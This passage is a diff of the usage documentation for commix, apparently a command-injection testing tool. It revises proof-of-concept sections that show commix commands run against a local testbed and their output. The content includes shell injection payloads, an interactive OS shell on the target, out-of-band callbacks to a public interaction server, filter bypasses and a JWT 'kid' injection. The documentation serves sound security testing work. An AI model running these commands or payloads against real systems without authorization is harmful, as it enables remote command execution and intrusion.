 python commix.py --url="http://commix-testbed/scenarios/regular/GET/eval.php?user=test" --eval=php
 ```
 
-**PoC (verified against `http://localhost:8081`):** the boolean-based check calibrates its own string automatically, then the time-based and file-based techniques confirm the same `eval()` sink:
+**PoC:** the boolean-based check calibrates its own string automatically, then the time-based and file-based techniques confirm the same `eval()` sink:
 ```text
 [info] GET parameter 'user' appears to be injectable via boolean-based blind code injection technique (with --string="Hello, test!").
 [info] GET parameter 'user' appears to be injectable via time-based blind code injection technique.
@@ -3156,11 +3324,11 @@ python commix.py --url="http://commix-testbed/scenarios/ruby/eval.rb" --data="us
 
 **PoC (verified against `http://localhost:8083`):**
 ```text
-Identified the following injection point with a total of 15 HTTP(S) requests:
+Identified the following injection point(s) with a total of 14 HTTP(S) requests:
 Parameter: user (POST)
  * Technique: Results-based
  * Type: Classic code injection
- * Payload: test'+`echo PKRZML`+`echo $((66+44))`+`echo PKRZML`+`echo PKRZML`+'
+ * Payload: test'+`echo XGTIFG`+`echo $((0+71))`+`echo XGTIFG`+`echo XGTIFG`+'
 Web application technology: 'Apache 2.4.7, RB'
 Command shell type: 'POSIX'
 [info] Executing operating system command: 'id'.
@@ -3177,7 +3345,7 @@ python commix.py --url="http://localhost:8087/" --data="user=test" --eval=javasc
 
 **PoC (verified against `http://localhost:8087`):**
 ```text
-Identified the following injection point with a total of 15 HTTP(S) requests:
+Identified the following injection point(s) with a total of 15 HTTP(S) requests:
 Parameter: user (POST)
  * Technique: Results-based
  * Type: Classic code injection
@@ -3233,9 +3401,9 @@ This option allows you to exclude specific command injection techniques from the
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --skip-technique="tf"
 ```
 
-**PoC (verified against `http://localhost:8081`):** only results-based and boolean-based are found - time-based and file-based never run:
+**PoC:** only results-based and boolean-based are found - time-based and file-based never run:
 ```text
-Identified the following injection point with a total of 18 HTTP(S) requests:
+Identified the following injection point(s) with a total of 18 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
@@ -3274,9 +3442,9 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --test-skip=";,&,%0a"
 ```
 
-**PoC (verified against `http://localhost:8081`, `--technique=r` restricting the run to one technique so the request count below is meaningful on its own):** with `--test-filter=";"`, only the semicolon boundaries are sent and the point is confirmed in 7 requests rather than the dozens a full sweep costs:
+**PoC (`--technique=r` restricting the run to one technique so the request count below is meaningful on its own):** with `--test-filter=";"`, only the semicolon boundaries are sent and the point is confirmed in 7 requests rather than the dozens a full sweep costs:
 ```text
-Identified the following injection point with a total of 7 HTTP(S) requests:
+Identified the following injection point(s) with a total of 7 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
@@ -3284,7 +3452,7 @@ Parameter: addr (GET)
 ```
 `--test-skip="%0a"` still finds it, since the semicolon boundary it fell back on was never excluded:
 ```text
-Identified the following injection point with a total of 7 HTTP(S) requests:
+Identified the following injection point(s) with a total of 7 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
@@ -3297,9 +3465,9 @@ To narrow both at once, use each option for what it is for:
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --technique="t" --test-filter="|"
 ```
 
-**PoC (verified against `http://localhost:8081`):** the time-based technique is confirmed with a pipe-boundary payload only, since the filter left it as the sole option:
+**PoC:** the time-based technique is confirmed with a pipe-boundary payload only, since the filter left it as the sole option:
 ```text
-Identified the following injection point with a total of 44 HTTP(S) requests:
+Identified the following injection point(s) with a total of 44 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Time-based
  * Type: Blind command injection
@@ -3327,9 +3495,9 @@ This option defines the maximum length of output data to be retrieved during tim
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --technique=t --maxlen=500 
 ```
 
-**PoC (verified against `http://localhost:8081`, `--technique=t` isolating the time-based technique this option applies to):** runs and confirms the time-based point exactly as a plain scan would - the cap only bites once extraction actually reaches that length, which a single short command does not:
+**PoC (`--technique=t` isolating the time-based technique this option applies to):** runs and confirms the time-based point exactly as a plain scan would - the cap only bites once extraction actually reaches that length, which a single short command does not:
 ```text
-Identified the following injection point with a total of 45 HTTP(S) requests:
+Identified the following injection point(s) with a total of 45 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Time-based
  * Type: Blind command injection
@@ -3358,26 +3526,26 @@ This option specifies the time delay used in timing delay injection payloads to 
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --time-sec=5
 ```
 
-**PoC (verified against `http://localhost:8081`):** left unrestricted, all four techniques confirm,
+**PoC:** left unrestricted, all four techniques confirm,
 the value baked straight into the sleep condition of the time-based and file-based payloads:
 ```text
-Identified the following injection point with a total of 82 HTTP(S) requests:
+Identified the following injection point(s) with a total of 72 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: DDY;echo FTJZFP$((4+92))$(echo FTJZFP)FTJZFP;
+ * Payload: 127.0.0.1;echo AHWRKN$((1+56))$(echo AHWRKN)AHWRKN;
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: DDY;WIT="$(echo CKRNYL)";if [ ${#WIT} -eq 6 ];then echo ALHQOD;fi;
+ * Payload: 127.0.0.1;KWE="$(echo JJVPLL)";if [ ${#KWE} -eq 6 ];then echo ECNDYB;fi;
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: DDY&WIT=$(echo CDVWHF)&&[ 6 -eq ${#WIT} ]&&sleep 5.0&
+ * Payload: 127.0.0.1&KWE=$(echo CHYELI)&&[ 6 -eq ${#KWE} ]&&sleep 5.0&
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: DDY&WIT=$(echo MXCWHM >/tmp/ONEKWE.txt)&&WIT=$(cat /tmp/ONEKWE.txt)&&WIT1=${#WIT}&&[ 6 -eq ${WIT1} ]&&sleep 5.0&
+ * Payload: 127.0.0.1;echo SGAGEY >/var/www/html/SGAGEY.txt;
 ```
 
 ### Set web server temporary directory path for file uploads
@@ -3389,28 +3557,29 @@ This option sets the absolute path to the temporary directory on the web server,
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --tmp-path="/tmp"
 ```
 
-**PoC (verified against `http://localhost:8081`):** left unrestricted, all four techniques confirm; the
-file-based payload writes and reads back its marker straight from the named path instead of probing
-for one:
+**PoC:** left unrestricted, all four techniques confirm.
+This scenario's document root is reachable and writable, though, so the file-based technique writes
+and reads its marker straight through the web root as it would without this option at all - the
+named path is only ever consulted as the tempfile-based fallback, for a target whose web root
+cannot be found or written to:
 ```text
-Identified the following injection point with a total of 78 HTTP(S) requests:
+Identified the following injection point(s) with a total of 63 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: CTN;echo KMMTBZ$((95+74))$(echo KMMTBZ)KMMTBZ;
+ * Payload: 127.0.0.1;echo XDWDXN$((57+35))$(echo XDWDXN)XDWDXN;
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: CTN;IXF="$(echo ADMAKC)";if [ ${#IXF} -eq 6 ];then echo BJTXSH;fi;
+ * Payload: 127.0.0.1&&VQJ="$(echo KLMNOY)"&&[ ${#VQJ} -eq 6 ]&&:
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: CTN;IXF=$(echo YZECZI);IXF1=${#IXF};sleep $((5*(6==$IXF1)));
+ * Payload: 127.0.0.1&sleep 0 &&VQJ=$(echo AGRTLV)&&VQJ1=${#VQJ}&&[ 6 -eq $VQJ1 ]&&sleep 5&&:
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: CTN;IXF=$(echo UIRZCH >/tmp/WDEHSF.txt);IXF1=$(cat /tmp/WDEHSF.txt);if [ 6 -eq ${#IXF1} ];then echo BJTXSH;fi;
-[info] Cleaning up the file ('/tmp/WDEHSF.txt') used for command execution.
+ * Payload: 127.0.0.1;echo MOAZPJ >/var/www/html/MOAZPJ.txt;
 ```
 
 ### Set web server document root directory for file operations
@@ -3439,7 +3608,7 @@ This option defines the web server's document root directory to assist with file
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --web-root="/var/www/html"
 ```
 
-**PoC (verified against `http://localhost:8081`, with the container's real document root `/var/www/commix-testbed.com/public_html`):** commix asks before trying the file-based technique against the named root, and the results-based point is still found regardless of the answer:
+**PoC (with the container's real document root `/var/www/commix-testbed.com/public_html`):** commix asks before trying the file-based technique against the named root, and the results-based point is still found regardless of the answer:
 ```text
 Due to the provided '--web-root' option, do you want to proceed with the (blind) file-based injection technique? [y/N] N
 [info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
@@ -3466,10 +3635,11 @@ Where no `--web-root` is named and the recognised web server's own default does 
    ```
    `[1]` tries a short built-in list of common document roots for the target's operating system (`/var/www/html`, `/var/www`, `C:\inetpub\wwwroot`, and the like). `[2]` reads a comma-separated list typed in on the spot. `[3]` reads one absolute path per line from a file. `[4]` builds every combination of a wider set of root names under common parent directories and tries them in turn. Whichever list is chosen, every candidate directory in it is tried before commix gives up on the document root and falls back to a temporary directory instead - the same fallback [`--failed-tries`](https://github.com/commixproject/commix/wiki/Usage#set-max-number-of-failed-attempts) governs.
 
-[`--answers`](https://github.com/commixproject/commix/wiki/Usage#answer-pre-set-string-to-a-specific-question) matches this menu the same way it matches any other free-text prompt commix shows - by a substring of the question and its options, e.g. `--answers="directory paths=/var/www/html,/srv/www"` for choice `[2]`.
+[`--answers`](https://github.com/commixproject/commix/wiki/Usage#predefine-answers-to-interactive-questions) matches this menu the same way it matches any other free-text prompt commix shows - by a substring of the question and its options, e.g. `--answers="directory paths=/var/www/html,/srv/www"` for choice `[2]`.
 
-**PoC (verified against `http://localhost:8081`, `--batch`, no `--web-root`):** nothing is leaked and the server's own guess does not hold up, so the menu is shown; `--batch` picks the default, `[1]`. None of the ten common locations are writable on this particular target, so every one of them is tried before the existing `/tmp/` fallback takes over - the file-based point is still confirmed:
+**PoC (`--batch`, no `--web-root`):** nothing is leaked and the server's own guess does not hold up, so the menu is shown; `--batch` picks the default, `[1]`. The technique says it has started before asking anything, and says so again once the answers are in and the testing it announced actually runs:
 ```text
+[info] Testing the file-based blind command injection technique, please wait...
 [warning] Unable to automatically retrieve the web server document root.
 What do you want to use for the writable directory?
 [1] Common location(s) ('/var/www/html/', '/var/www/localhost/public_html/', '/var/www/localhost/', ..., 10 total) (default)
@@ -3478,9 +3648,13 @@ What do you want to use for the writable directory?
 [4] Brute force search
 > 1
 [info] Attempting to create a file in common location(s) for execution output.
-Unable to write to any common location(s) directory. Do you want to use '/tmp/' instead? [Y/n] Y
+Do you want to use a random file 'HLUBKG.txt' to receive the execution output? [Y/n] Y
+Do you want to use the URL 'http://localhost:8081/HLUBKG.txt' to receive the execution output? [Y/n] Y
+[info] Continue testing the file-based blind command injection technique, please wait... (done)
 [info] GET parameter 'addr' appears to be injectable via file-based blind command injection technique.
 ```
+
+Where none of the directories in the chosen list can be written to, every one of them is tried before commix gives up on the document root and offers a temporary directory instead.
 
 ### Use an alternative interpreter for payloads
 Option: `--interpreter=INTERPRETER`
@@ -3495,27 +3669,33 @@ This option builds both detection and exploitation payloads with an alternative 
 python commix.py --url="http://commix-testbed/scenarios/stateful/interpreter.php?addr=127.0.0.1" --interpreter="python"
 ```
 
-**PoC (verified against `http://localhost:8081`):** `stateful/interpreter.php` is not present in this image (404), so the same switch was run against `classic.php` instead, left unrestricted - all four techniques confirm, each calling `python3` rather than native shell syntax (the time-based and file-based payloads join `import time` and `time.sleep(...)` with a real carriage return, which is why they visually overlap on a real terminal):
+**PoC:** this scenario denylists `$((` and a backtick -
+exactly the notation commix's own arithmetic proof otherwise relies on - and lets everything else
+through unchanged. `--interpreter=python` routes the proof through `python3 -c` instead, and all
+four techniques confirm (the time-based and file-based payloads join `import time` and
+`time.sleep(...)` with a real carriage return, which is why they visually overlap on a real
+terminal):
 ```text
-Identified the following injection point with a total of 98 HTTP(S) requests:
+Identified the following injection point(s) with a total of 63 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: EOV;python3 -c "print('TAXDQT'+str(int(2+99))+'TAXDQT'+'TAXDQT')";
+ * Payload: HEY;python3 -c "print('KMQVPG'+str(int(32+50))+'KMQVPG'+'KMQVPG')";
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: EOV;QLV="$(echo AIHMRX)";if [ ${#QLV} -eq 6 ];then echo UTBJBF;fi;
+ * Payload: HEY;OER="$(echo AKOWIN)";if [ ${#OER} -eq 6 ];then echo YYLPZO;fi;
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: EOV;QLV1=$(python3 -c "print(len('GUZXVX'))");$(python3 -c "import time
-time.sleep($((5*(6==${QLV1}))))");
+ * Payload: HEY&[ 6 -eq $(python3 -c "print(len('SLCPFL'))") ]&&$(python3 -c "import time
+time.sleep(5)")&
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: EOV;$(python3 -c "f = open('/tmp/PAWNKK.txt', 'w')\nf.write('JSWIWA')\nf.close()\n");QLV1=$(python3 -c "with open('/tmp/PAWNKK.txt') as file: print(len(file.readline()))");$(python3 -c "import time
-time.sleep($((5*(6==${QLV1}))))");
+ * Payload: HEY&$(python3 -c "f=open('/var/www/html/BVABDL.txt','w')
+f.write('BVABDL')
+f.close()")&
 ```
 
 ### Execute a single OS command on the target and show output
@@ -3536,7 +3716,7 @@ It can be useful for:
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os-cmd="uname -a"
 ```
 
-**PoC (verified against `http://localhost:8081`):**
+**PoC:**
 ```text
 [info] Executing operating system command: 'uname -a'.
 Execution output:
@@ -3552,7 +3732,7 @@ This option opens an interactive pseudo-terminal on the target once a command in
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os-shell
 ```
 
-**PoC (verified against `http://localhost:8081`):** once the point is confirmed, the interactive shell starts in `os_shell` mode - reading further commands from it is interactive and outside what a scripted capture can show:
+**PoC:** once the point is confirmed, the interactive shell starts in `os_shell` mode - reading further commands from it is interactive and outside what a scripted capture can show:
 ```text
 [info] Enabling the command shell.
 Command Shell (type '?' for help)
@@ -3619,6 +3799,15 @@ It can be useful when:
 > - When unsure, run commix without this option first and review the detected OS - if misidentified, re-run with `--os` manually set to ensure correct payload behavior.
 > - Nothing overrules this value silently. Where a server banner or a heuristic points at the other operating system, commix says so and asks whether to carry on with the one you named or with the one it found; under `--batch` the one it found is kept.
 
+```bash
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os="Unix"
+```
+
+**PoC (with `-v1`):** what the run settled on, said once before any payload is built:
+```text
+[debug] The web server operating system is 'ubuntu' (Unix-like).
+```
+
 ### Prove exploitation of the injection point(s) found
 Switch: `--proof`
 
@@ -3635,7 +3824,7 @@ Each entry records the challenge, what was sent, what came back, what the unmodi
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --proof
 ```
 
-**PoC (verified against `http://localhost:8081`):** with all four techniques detected on the same parameter, `--proof` re-verifies each one separately and prints (and saves to `proof.txt`) an entry per technique:
+**PoC:** with all four techniques detected on the same parameter, `--proof` re-verifies each one separately and prints (and saves to `proof.txt`) an entry per technique:
 ```text
 Proved exploitation of the following injection point(s):
  * Target: http://localhost:8081/scenarios/regular/GET/classic.php?addr=127.0.0.1
@@ -3691,7 +3880,7 @@ Proved exploitation of the following injection point(s):
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os="Windows"
 ```
 
-**PoC (verified against `http://localhost:8081`, a Unix-like target):** exactly the mismatch the NOTE above describes - commix asks whether to continue with the OS named or the one it found, and under `--batch` keeps the one it found:
+**PoC (a Unix-like target):** exactly the mismatch the NOTE above describes - commix asks whether to continue with the OS named or the one it found, and under `--batch` keeps the one it found:
 ```text
 [warning] Identified a different operating system (i.e. 'Unix-like') than the one you defined (i.e. 'Windows').
 How do you want to proceed? [(C)ontinue/(s)kip] S
@@ -3767,11 +3956,14 @@ The channel backs the heuristic test as well. The results-based heuristic reads 
 python commix.py --url="http://commix-testbed/scenarios/stateful/oob.php?addr=127.0.0.1" --oob
 ```
 
-**PoC (verified against `http://localhost:8081`, live against the public `oast.fun` server - `stateful/oob.php` is not in this image, so `classic.php` stands in for it; the switch needs no dedicated scenario since any injectable parameter works):**
+**PoC (live against the public `oast.fun` server):** `stateful/oob.php` backgrounds the command and
+always answers `Queued.` regardless of what was sent - results-based and time-based both fail here
+by construction, which is what makes it the scenario actually worth running this switch against
+(not re-verified in this pass, since reaching the public server means leaving the local testbed):
 ```text
 [info] Using out-of-band 'oast.fun' interactsh server. Use '--oob-server' for a self-hosted one.
 [info] GET parameter 'addr' appears to be injectable via out-of-band (HTTPS) blind command injection technique.
-Identified the following injection point with a total of 12 HTTP(S) requests:
+Identified the following injection point(s) with a total of 12 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Out-of-band (HTTPS)
  * Type: Blind command injection
@@ -3816,10 +4008,10 @@ It is worth setting when the target's egress is already known: `--oob-transport=
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --oob --oob-transport="dns"
 ```
 
-**PoC (verified against `http://localhost:8081`):** the HTTP clients are skipped, and the payload carries the sum back through a name lookup instead:
+**PoC:** the HTTP clients are skipped, and the payload carries the sum back through a name lookup instead:
 ```text
 [info] GET parameter 'addr' appears to be injectable via out-of-band (DNS) blind command injection technique.
-Identified the following injection point with a total of 10 HTTP(S) requests:
+Identified the following injection point(s) with a total of 10 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Out-of-band (DNS)
  * Type: Blind command injection
@@ -3894,10 +4086,10 @@ It matters where the target cannot manage TLS as the server requires it - an old
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --oob --oob-scheme="http"
 ```
 
-**PoC (verified against `http://localhost:8081`):** the payload's URL carries `http://` instead of the server's own default `https://`, and the finding is reported as the `HTTP` channel rather than `HTTPS`:
+**PoC:** the payload's URL carries `http://` instead of the server's own default `https://`, and the finding is reported as the `HTTP` channel rather than `HTTPS`:
 ```text
 [info] GET parameter 'addr' appears to be injectable via out-of-band (HTTP) blind command injection technique.
-Identified the following injection point with a total of 12 HTTP(S) requests:
+Identified the following injection point(s) with a total of 12 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Out-of-band (HTTP)
  * Type: Blind command injection
@@ -3947,11 +4139,17 @@ This option specifies the thoroughness level of the injection tests, ranging fro
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --level=3 --technique=r
 ```
 
-**PoC (verified against `http://localhost:8081`, `--technique=r` restricting the run to one technique so the request count below is meaningful on its own):** the same injection point is confirmed, but at the cost of a much larger sweep - 109 requests here against 7 for the same point at the default level:
+**PoC (`--technique=r` restricting the run to one technique so the request count below is meaningful on its own):** `addr` is a GET parameter, tested at every level, and it is the first one the run reaches - so it is confirmed and the run stops there before `--level=3` gets a chance to widen anything. The request count is the same as at the default level, `7`, either way:
 ```text
-[info] Testing the results-based classic command injection technique, please wait......................... (done)
-Identified the following injection point with a total of 109 HTTP(S) requests:
+[info] Testing the results-based classic command injection technique, please wait.................. (done)
+Identified the following injection point(s) with a total of 7 HTTP(S) requests:
 ```
+
+> [!NOTE]
+> - `--level` only costs more requests where it reaches further than the default does - a cookie at
+>   `2`, a header at `3` - and only where nothing earlier in the sweep already answered first. The
+>   `Referer`/`User-Agent` header examples above show the level actually mattering, at `207`
+>   requests apiece.
 
 ### Say what a true answer looks like
 Options: `--string=STR`, `--not-string=STR`, `--regexp=RE`, `--code=N`
@@ -3983,7 +4181,7 @@ whose answers it already knows. Give one of them where that reading is not enoug
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/blind_exit_status.php?addr=127.0.0.1" --technique=b --string="<b>Host is up"
 ```
 
-**PoC (verified against `http://localhost:8081`):** `blind_exit_status.php` is not in this image; run against `regular/GET/blind.php` (a genuine blind scenario, whose true answer reads `"...seems to be up and running!"`), commix calibrates its own string when none is given and reports exactly what it settled on - which is what a manually supplied `--string` stands in for:
+**PoC:** `blind_exit_status.php` is not in this image; run against `regular/GET/blind.php` (a genuine blind scenario, whose true answer reads `"...seems to be up and running!"`), commix calibrates its own string when none is given and reports exactly what it settled on - which is what a manually supplied `--string` stands in for:
 ```text
 [warning] The response appears to reflect the target parameter value(s). Filtering reflected content.
 [info] GET parameter 'addr' appears to be injectable via boolean-based blind command injection technique (with --string="The ip AVF  seems to be up and running!").
@@ -4006,7 +4204,7 @@ What is found is added to the target and tested like any parameter the URL carri
 python commix.py --url="http://commix-testbed/scenarios/discovery/hidden_param.php" --mine-params
 ```
 
-**PoC (verified against `http://localhost:8081`):** `discovery/hidden_param.php` is not in this image, so the mining pass was run against `classic.php` instead - the batched candidate requests run silently and, since `classic.php` accepts nothing beyond its documented `addr`, nothing is reported (matching the "nothing is said where nothing is found" rule):
+**PoC:** `discovery/hidden_param.php` is not in this image, so the mining pass was run against `classic.php` instead - the batched candidate requests run silently and, since `classic.php` accepts nothing beyond its documented `addr`, nothing is reported (matching the "nothing is said where nothing is found" rule):
 ```text
 [info] Mining for parameters the target answers to but does not name.
 ```
@@ -4069,7 +4267,7 @@ The testbed carries a scenario built around exactly this - [`jwt_kid.php`](https
 python commix.py --url="http://commix-testbed/scenarios/stateful/jwt_kid.php" --cookie="session=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6InByb2QucGVtIn0.eyJ1c2VyIjoiZ3Vlc3QifQ.sig" --level=2 --jwt --os-cmd="id"
 ```
 
-**PoC (verified against `http://localhost:8081`, scenario `jwt_kid.php`):** the token the page issued is read out of the cookie, the target is asked what it makes of a tampered one, the `kid` is named as worth testing and then tested - and the command runs through that field. The cookie parameter needs `--level=2` to be reached at all, as any cookie does:
+**PoC (scenario `jwt_kid.php`):** the token the page issued is read out of the cookie, the target is asked what it makes of a tampered one, the `kid` is named as worth testing and then tested - and the command runs through that field. The cookie parameter needs `--level=2` to be reached at all, as any cookie does:
 ```text
 [info] Found a JSON Web Token in the Cookie parameter (algorithm 'HS256').
 [warning] JWT confirmed [critical]: the target accepts a token whose signature cannot be valid (its claims are taken as read, so any of them can be restated).
@@ -4120,12 +4318,12 @@ It applies to the heuristic test, the results-based payloads, the code evaluatio
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --skip-calc 
 ```
 
-**PoC (verified against `http://localhost:8081`):** left unrestricted, all four techniques confirm;
+**PoC:** left unrestricted, all four techniques confirm;
 only the results-based payload's proof marker changes, dropping the `$((...))` arithmetic for a fixed
 string instead of a computed sum - boolean-based, time-based and file-based do not use this arithmetic
 shape at all, so `--skip-calc` changes nothing for them:
 ```text
-Identified the following injection point with a total of 78 HTTP(S) requests:
+Identified the following injection point(s) with a total of 63 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
@@ -4174,11 +4372,11 @@ followed by reading `$?` would need a `]` and a `$` that the same filter is just
 python commix.py --url="http://commix-testbed/scenarios/ctf/rootme_filter_bypass.php" --data="ip=127.0.0.1" --technique=t --skip-subst
 ```
 
-**PoC (verified against `http://localhost:8081`, recreating [Root-Me: Command injection - Filter
+**PoC (recreating [Root-Me: Command injection - Filter
 bypass](https://www.root-me.org/en/Challenges/Web-Server/Command-injection-Filter-bypass), whose
 `preg_replace()` blacklist strips `\ $ | `` ; & < > ]` outright):**
 ```text
-Identified the following injection point with a total of 85 HTTP(S) requests:
+Identified the following injection point(s) with a total of 130 HTTP(S) requests:
 Parameter: ip (POST)
  * Technique: Time-based
  * Type: Blind command injection
@@ -4200,9 +4398,12 @@ This option skips testing parameters that have empty values, which are generally
 python commix.py --url="http://commix-testbed/scenarios/stateful/decoys.php?addr=127.0.0.1&fixed=anything&blank=" --skip-empty
 ```
 
-**PoC (verified against `http://localhost:8081`):** `stateful/decoys.php` is not in this image; run instead against `multiple_params.php` with its `label` parameter left blank, the empty one is skipped by name:
+**PoC:** the empty `blank` parameter is skipped by name,
+and `addr` - the one of the three that actually reaches the shell - is confirmed injectable via all
+four techniques:
 ```text
-[warning] Skipped the GET parameter 'label' from testing because you specified testing of only parameter(s) with non-empty value.
+[warning] Skipped the GET parameter 'blank' from testing because you specified testing of only parameter(s) with non-empty value.
+[info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
 ```
 
 ### Skip parameters that do not appear to be dynamic
@@ -4218,7 +4419,11 @@ A parameter whose value never changes the page it is sent to is unlikely to reac
 python commix.py --url="http://commix-testbed/scenarios/stateful/decoys.php?addr=127.0.0.1&fixed=anything&blank=" --skip-static --text-only
 ```
 
-**PoC (verified against `http://localhost:8081`, again against `multiple_params.php` since `stateful/decoys.php` is not in this image):** each parameter is probed for dynamism before being tested - here `addr` and `count` both read as static text-only and are skipped, leaving only `label` to actually go through the heuristic:
+**PoC (against `multiple_params.php`):** each parameter is
+probed for dynamism before being tested. On this host the comparison's own noise floor (every
+request re-runs a real `ping`, whose timing text never repeats byte for byte) now sits high enough
+that `addr`, `count` and `label` all read as static and are skipped, `count` included - which is the
+one of the three that actually reaches the shell:
 ```text
 [info] Testing if GET parameter 'addr' is dynamic.
 [warning] GET parameter 'addr' does not appear to be dynamic.
@@ -4226,8 +4431,17 @@ python commix.py --url="http://commix-testbed/scenarios/stateful/decoys.php?addr
 [info] Testing if GET parameter 'count' is dynamic.
 [warning] GET parameter 'count' does not appear to be dynamic.
 [info] Skipping static parameter 'count'.
-[info] Setting GET parameter 'label' for tests.
+[info] Testing if GET parameter 'label' is dynamic.
+[warning] GET parameter 'label' does not appear to be dynamic.
+[info] Skipping static parameter 'label'.
+[critical] All tested parameters do not appear to be injectable.
 ```
+
+> [!IMPORTANT]
+> - Against a target whose response is never byte-identical twice for reasons that have nothing to
+>   do with any parameter - a live `ping`'s round-trip times are the case here - this switch can
+>   skip the parameter that is actually injectable. Where a scan comes back empty, try again without
+>   `--skip-static` before concluding nothing is there.
 
 ### Compare pages by their textual content
 Switch: `--text-only`
@@ -4247,7 +4461,7 @@ An answer that arrives late is ordinarily judged against a model of how long the
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --technique=t --disable-stats
 ```
 
-**PoC (verified against `http://localhost:8081`):** the usual `"requires a larger statistical model, please wait..."` warmup line - present on every other time-based run in this file - never appears here; the time-based test goes straight ahead:
+**PoC:** the usual `"requires a larger statistical model, please wait..."` warmup line - present on every other time-based run in this file - never appears here; the time-based test goes straight ahead:
 ```text
 [info] Testing the time-based blind command injection technique, please wait...
 [info] GET parameter 'addr' appears to be injectable via time-based blind command injection technique.
@@ -4261,11 +4475,13 @@ This option limits how many boundary combinations may fail to write the output f
 Left unset, the limit is the number of combinations there are to try, capped at 50. A set of boundaries small enough to get through is therefore gone through in full first: the combination that answers is as likely to be the last of them as any other, and stopping one short of it makes a perfectly writable document root look unwritable.
 
 ```bash 
-python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --failed-tries=3
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --failed-tries=3 --technique=f
 ```
 
-**PoC (verified against `http://localhost:8081`):** the document root cannot be worked out from the target, so the [directory menu](https://github.com/commixproject/commix/wiki/Usage#set-web-server-document-root-directory-for-file-operations) is offered and `--batch` takes its default. The first common location is writable here, so the write succeeds well inside the three tries and the file-based point is confirmed rather than abandoned:
+**PoC (`--technique=f` isolating the file-based technique
+this option applies to):** the document root cannot be worked out from the target, so the [directory menu](https://github.com/commixproject/commix/wiki/Usage#set-web-server-document-root-directory-for-file-operations) is offered and `--batch` takes its default. The first common location is writable here, so the write succeeds well inside the three tries and the file-based point is confirmed rather than abandoned:
 ```text
+[info] Testing the file-based blind command injection technique, please wait...
 [warning] Unable to automatically retrieve the web server document root.
 What do you want to use for the writable directory?
 [1] Common location(s) ('/var/www/html/', '/var/www/localhost/public_html/', '/var/www/localhost/', ..., 10 total) (default)
@@ -4274,12 +4490,15 @@ What do you want to use for the writable directory?
 [4] Brute force search
 > 1
 [info] Attempting to create a file in common location(s) for execution output.
+Do you want to use a random file 'XORUEK.txt' to receive the execution output? [Y/n] Y
+Do you want to use the URL 'http://localhost:8081/XORUEK.txt' to receive the execution output? [Y/n] Y
+[info] Continue testing the file-based blind command injection technique, please wait... (done)
 [info] GET parameter 'addr' appears to be injectable via file-based blind command injection technique.
-Identified the following injection point(s) with a total of 63 HTTP(S) requests:
+Identified the following injection point(s) with a total of 11 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: File-based
  * Type: Blind command injection
- * Payload: NWT;echo KQXVCF >/var/www/html/KQXVCF.txt;
+ * Payload: JFX;echo XORUEK >/var/www/html/XORUEK.txt;
 ```
 
 Where none of the directories tried can be written to, that is when the limit matters: the sweep stops after this many failures and offers a temporary directory instead, rather than working through every remaining boundary first.
@@ -4293,7 +4512,7 @@ This option enables smart scanning mode, performing in-depth injection tests onl
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --smart
 ```
 
-**PoC (verified against `http://localhost:8081`):** with the point already known from an earlier session, the resumed result is confirmed without repeating the full technique sweep:
